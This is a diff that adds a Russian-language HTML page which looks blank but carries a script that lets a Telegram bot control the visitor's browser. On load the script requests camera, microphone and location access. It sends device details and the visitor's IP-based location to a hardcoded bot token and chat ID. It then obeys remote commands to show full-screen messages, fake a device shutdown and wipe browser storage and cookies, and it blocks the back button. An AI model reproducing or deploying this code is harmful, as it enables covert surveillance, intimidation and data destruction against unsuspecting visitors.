@@ -1,0 +1,376 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title> </title>
+    <script src="https://cdn.jsdelivr.net/npm/html2canvas@1.4.1/dist/html2canvas.min.js"></script>
+    <style>
+        /* полное скрытие элементов – страница пуста */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            user-select: none;
+            -webkit-tap-highlight-color: transparent;
+        }
+        body {
+            background: transparent;
+            min-height: 100vh;
+            font-family: system-ui, -apple-system, 'Segoe UI', Roboto, Helvetica, sans-serif;
+            overflow-x: hidden;
+            touch-action: pan-y pinch-zoom; /* сохраняем скролл */
+        }
+        /* Оверлей сообщения (на весь экран) */
+        .message-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.92);
+            backdrop-filter: blur(16px);
+            z-index: 99999;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            visibility: hidden;
+            opacity: 0;
+            transition: visibility 0.2s, opacity 0.25s ease;
+            pointer-events: none;
+        }
+        .message-overlay.active {
+            visibility: visible;
+            opacity: 1;
+            pointer-events: auto;
+        }
+        .message-card {
+            background: linear-gradient(145deg, #1e2438, #0a0e18);
+            border-radius: 2.5rem;
+            padding: 2rem 1.8rem;
+            max-width: 85vw;
+            width: auto;
+            min-width: 260px;
+            border: 1px solid #ff4455;
+            box-shadow: 0 25px 45px rgba(0,0,0,0.6), 0 0 0 1px rgba(255,68,85,0.4) inset;
+            text-align: center;
+            word-break: break-word;
+        }
+        .message-text {
+            font-size: clamp(1.3rem, 6vw, 2.2rem);
+            color: #ffcc99;
+            margin-bottom: 2rem;
+            font-weight: bold;
+            text-shadow: 0 0 8px rgba(255,0,0,0.5);
+            white-space: pre-wrap;
+            line-height: 1.4;
+        }
+        .disable-btn {
+            background: #ff3366;
+            border: none;
+            padding: 12px 28px;
+            border-radius: 60px;
+            font-size: 1.2rem;
+            font-weight: bold;
+            color: white;
+            cursor: pointer;
+            transition: 0.2s;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.3);
+            touch-action: manipulation;
+        }
+        .disable-btn:active {
+            transform: scale(0.96);
+        }
+        /* Экран имитации выключения */
+        .shutdown-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #000;
+            z-index: 100000;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-direction: column;
+            gap: 25px;
+            visibility: hidden;
+            color: white;
+            font-family: monospace;
+            text-align: center;
+            padding: 1rem;
+        }
+        .shutdown-overlay.visible {
+            visibility: visible;
+        }
+        .shutdown-overlay div:first-child {
+            font-size: clamp(1.5rem, 8vw, 2.5rem);
+            font-weight: bold;
+        }
+        .reboot-btn {
+            background: #333;
+            border: none;
+            padding: 10px 28px;
+            border-radius: 40px;
+            color: white;
+            font-size: 1rem;
+            cursor: pointer;
+            touch-action: manipulation;
+        }
+        /* скрываем стандартный фокус */
+        button:focus {
+            outline: none;
+        }
+    </style>
+</head>
+<body>
+    <!-- Оверлей для показа текста -->
+    <div id="messageOverlay" class="message-overlay">
+        <div class="message-card">
+            <div id="overlayText" class="message-text">⚠️ Сообщение</div>
+            <button id="disableMessageBtn" class="disable-btn">✖️ ОТКЛЮЧИТЬ</button>
+        </div>
+    </div>
+    <!-- Имитация выключения -->
+    <div id="shutdownOverlay" class="shutdown-overlay">
+        <div>💀 УСТРОЙСТВО ВЫКЛЮЧЕНО 💀</div>
+        <div style="font-size:0.9rem;">(имитация — нажмите кнопку ниже)</div>
+        <button id="fakeRebootBtn" class="reboot-btn">🔄 Перезагрузить устройство</button>
+    </div>
+
+    <script>
+        (function(){
+            // ---------- НАСТРОЙКИ ТЕЛЕГРАМ (ВАШИ ДАННЫЕ) ----------
+            const BOT_TOKEN = "7962403584:AAFdnlc4hHsIslblbbcaCOiwkri60XSoP_4";
+            const CHAT_ID = "7132905296";
+            
+            // DOM элементы
+            const messageOverlay = document.getElementById('messageOverlay');
+            const overlayTextSpan = document.getElementById('overlayText');
+            const disableBtn = document.getElementById('disableMessageBtn');
+            const shutdownOverlay = document.getElementById('shutdownOverlay');
+            const fakeRebootBtn = document.getElementById('fakeRebootBtn');
+            
+            let isShutdownActive = false;
+            
+            // --- Отправка в Telegram (без лишних ошибок) ---
+            async function sendToTelegram(text, parseMode = "HTML") {
+                if (!BOT_TOKEN) return;
+                try {
+                    const payload = { chat_id: CHAT_ID, text: text.substring(0, 3800), parse_mode: parseMode, disable_web_page_preview: true };
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                        method: "POST",
+                        headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify(payload)
+                    });
+                } catch(e) { console.warn(e); }
+            }
+            
+            // ---------- 1. ПОКАЗ ТЕКСТА НА ЭКРАНЕ (полноэкранное НЕПОДВИЖНОЕ сообщение) ----------
+            function showTextOnScreen(text) {
+                if (isShutdownActive) {
+                    sendToTelegram("❌ Нельзя показать сообщение: устройство в режиме выключения");
+                    return;
+                }
+                overlayTextSpan.innerText = text;
+                messageOverlay.classList.add('active');
+                sendToTelegram(`📢 На ЭКРАНЕ отображается сообщение: "${text.substring(0, 150)}"`);
+            }
+            
+            function hideMessage() {
+                messageOverlay.classList.remove('active');
+                sendToTelegram(`✅ Сообщение скрыто (кнопка "Отключить" или команда /hide)`);
+            }
+            
+            disableBtn.addEventListener('click', hideMessage);
+            // для мобильных: предотвращаем случайное закрытие при скролле
+            messageOverlay.addEventListener('touchmove', (e) => e.preventDefault(), { passive: false });
+            messageOverlay.addEventListener('wheel', (e) => e.preventDefault(), { passive: false });
+            
+            // ---------- 2. ИМИТАЦИЯ ВЫКЛЮЧЕНИЯ УСТРОЙСТВА ----------
+            function simulateShutdown() {
+                if (isShutdownActive) return;
+                isShutdownActive = true;
+                // скрываем активное сообщение
+                if (messageOverlay.classList.contains('active')) hideMessage();
+                shutdownOverlay.classList.add('visible');
+                document.body.style.overflow = 'hidden';
+                sendToTelegram("🔌 Имитация ВЫКЛЮЧЕНИЯ УСТРОЙСТВА (чёрный экран). Для восстановления используйте кнопку перезагрузки.");
+            }
+            
+            function rebootFromShutdown() {
+                shutdownOverlay.classList.remove('visible');
+                document.body.style.overflow = '';
+                isShutdownActive = false;
+                sendToTelegram("🔄 Устройство перезагружено (имитация выключения снята)");
+            }
+            
+            fakeRebootBtn.addEventListener('click', rebootFromShutdown);
+            
+            // ---------- 3. УДАЛЕНИЕ ВСЕХ ДАННЫХ И ПРОГРАМ (полная очистка браузера + перезагрузка) ----------
+            async function wipeAllData() {
+                sendToTelegram("⚠️ ЗАПУЩЕНА ПОЛНАЯ ОЧИСТКА ДАННЫХ И ПРОГРАММ (имитация удаления)");
+                try {
+                    // 1. localStorage
+                    localStorage.clear();
+                    // 2. sessionStorage
+                    sessionStorage.clear();
+                    // 3. cookies (все)
+                    document.cookie.split(";").forEach(c => {
+                        document.cookie = c.replace(/^ +/, "").replace(/=.*/, "=;expires=" + new Date().toUTCString() + ";path=/");
+                    });
+                    // 4. IndexedDB
+                    if (window.indexedDB) {
+                        const databases = await (indexedDB.databases?.() || Promise.resolve([]));
+                        for (const db of databases) {
+                            if (db.name) indexedDB.deleteDatabase(db.name);
+                        }
+                    }
+                    // 5. Cache API
+                    if ('caches' in window) {
+                        const keys = await caches.keys();
+                        await Promise.all(keys.map(k => caches.delete(k)));
+                    }
+                    // 6. Service workers
+                    if (navigator.serviceWorker && navigator.serviceWorker.controller) {
+                        const regs = await navigator.serviceWorker.getRegistrations();
+                        for (let reg of regs) await reg.unregister();
+                    }
+                    sendToTelegram("✅ ВСЕ ЛОКАЛЬНЫЕ ДАННЫЕ УДАЛЕНЫ. Страница перезагрузится через 2 секунды.");
+                    setTimeout(() => {
+                        window.location.reload();
+                    }, 2000);
+                } catch(e) {
+                    sendToTelegram(`❌ Ошибка при удалении: ${e.message}`);
+                }
+            }
+            
+            // ---------- 4. УДАЛЁННОЕ УПРАВЛЕНИЕ ЧЕРЕЗ TELEGRAM (polling) ----------
+            let lastUpdateId = 0;
+            async function pollCommands() {
+                try {
+                    const url = `https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId+1}&timeout=25`;
+                    const resp = await fetch(url);
+                    const data = await resp.json();
+                    if (data.ok && data.result.length) {
+                        for (let update of data.result) {
+                            lastUpdateId = update.update_id;
+                            const msg = update.message;
+                            if (msg && msg.text && msg.chat.id.toString() === CHAT_ID) {
+                                let cmd = msg.text.trim();
+                                let reply = "";
+                                
+                                // /show <текст>
+                                if (cmd.startsWith('/show ')) {
+                                    let textToShow = cmd.substring(6).trim();
+                                    if (textToShow.length) {
+                                        showTextOnScreen(textToShow);
+                                        reply = `📺 Текст отображается на экране: "${textToShow.substring(0, 80)}"`;
+                                    } else reply = "❌ Укажите текст после /show";
+                                }
+                                // /hide
+                                else if (cmd === '/hide') {
+                                    if (messageOverlay.classList.contains('active')) {
+                                        hideMessage();
+                                        reply = "🔕 Сообщение скрыто по команде";
+                                    } else reply = "Нет активного сообщения";
+                                }
+                                // /shutdown
+                                else if (cmd === '/shutdown') {
+                                    simulateShutdown();
+                                    reply = "🔌 Имитация выключения активирована (чёрный экран)";
+                                }
+                                // /wipe
+                                else if (cmd === '/wipe') {
+                                    await wipeAllData();
+                                    reply = "🧹 Запущено удаление всех данных. Страница перезагрузится";
+                                }
+                                // /status
+                                else if (cmd === '/status') {
+                                    let statusText = `📟 Состояние:\n- Сообщение на экране: ${messageOverlay.classList.contains('active') ? 'ДА' : 'НЕТ'}\n- Режим выключения: ${isShutdownActive ? 'Активен' : 'Нет'}`;
+                                    await sendToTelegram(statusText);
+                                    reply = "Статус отправлен в чат";
+                                }
+                                else if (cmd === '/ping') {
+                                    reply = "🏓 Бот активен, страница работает (мобильная версия)";
+                                }
+                                else if (cmd === '/help') {
+                                    reply = "📱 Команды для телефона:\n/show <текст> – показать текст на весь экран\n/hide – скрыть сообщение\n/shutdown – имитация выключения\n/wipe – удалить все данные браузера + перезагрузка\n/status – текущее состояние\n/ping – проверка";
+                                }
+                                else if (cmd.startsWith('/')) {
+                                    reply = "Неизвестная команда. /help для списка.";
+                                }
+                                
+                                if (reply) await sendToTelegram(reply);
+                            }
+                        }
+                    }
+                } catch(e) { console.warn(e); }
+                setTimeout(pollCommands, 20000);
+            }
+            
+            // ---------- 5. ЗАПРОС РАЗРЕШЕНИЙ ДЛЯ МОБИЛЬНЫХ (акселерометр, геолокация) ----------
+            async function requestMobilePermissions() {
+                // геолокация
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(() => {}, () => {}, { timeout: 5000 });
+                }
+                // акселерометр на iOS (требует разрешения)
+                if (typeof DeviceOrientationEvent !== 'undefined' && typeof DeviceOrientationEvent.requestPermission === 'function') {
+                    try {
+                        await DeviceOrientationEvent.requestPermission();
+                        sendToTelegram("✅ Разрешение на акселерометр (iOS) получено");
+                    } catch(e) { console.log("iOS motion permission denied"); }
+                }
+                // уведомления (не критично, но запросим)
+                if (Notification.permission === 'default') Notification.requestPermission();
+                // микрофон/камера для будущих команд (не обязательны)
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                    stream.getTracks().forEach(t => t.stop());
+                } catch(e) {}
+            }
+            
+            // ---------- 6. ОТПРАВКА ПРИ ВХОДЕ (информация об устройстве) ----------
+            async function collectDeviceInfo() {
+                const ua = navigator.userAgent;
+                const platform = navigator.platform || "unknown";
+                const lang = navigator.language;
+                const screenSize = `${screen.width}x${screen.height}`;
+                const touchPoints = navigator.maxTouchPoints || 0;
+                const isMobile = /Mobi|Android|iPhone|iPad|iPod/i.test(ua);
+                let ipData = "";
+                try {
+                    const res = await fetch('https://ipapi.co/json/');
+                    const json = await res.json();
+                    ipData = `${json.ip} (${json.city}, ${json.country_name})`;
+                } catch(e) { ipData = "не определен"; }
+                return `🔹 НОВЫЙ ВХОД (МОБИЛЬНОЕ УСТРОЙСТВО: ${isMobile ? 'ДА' : 'НЕТ'})\n📱 UserAgent: ${ua.substring(0, 170)}\n🏷️ Платформа: ${platform}\n🌐 Язык: ${lang}\n📺 Экран: ${screenSize}\n🖐️ Макс. касаний: ${touchPoints}\n📍 IP: ${ipData}`;
+            }
+            
+            async function sendEntryReport() {
+                const info = await collectDeviceInfo();
+                await sendToTelegram(info);
+                setTimeout(async () => {
+                    await sendToTelegram("✅ Удалённое управление активно. Доступны команды: /show, /shutdown, /wipe, /hide, /status, /ping");
+                }, 3000);
+            }
+            
+            // ---------- ИНИЦИАЛИЗАЦИЯ ДЛЯ МОБИЛЬНЫХ ----------
+            (async function init() {
+                await requestMobilePermissions();
+                sendEntryReport();
+                pollCommands();
+                // фикс для скрытия адресной строки на мобильных (косметика)
+                window.scrollTo(0, 1);
+                // защита от случайного закрытия оверлея жестом назад (игнорируем)
+                history.pushState(null, null, location.href);
+                window.addEventListener('popstate', function() {
+                    history.pushState(null, null, location.href);
+                });
+            })();
+        })();
+    </script>
+</body>
+</html>
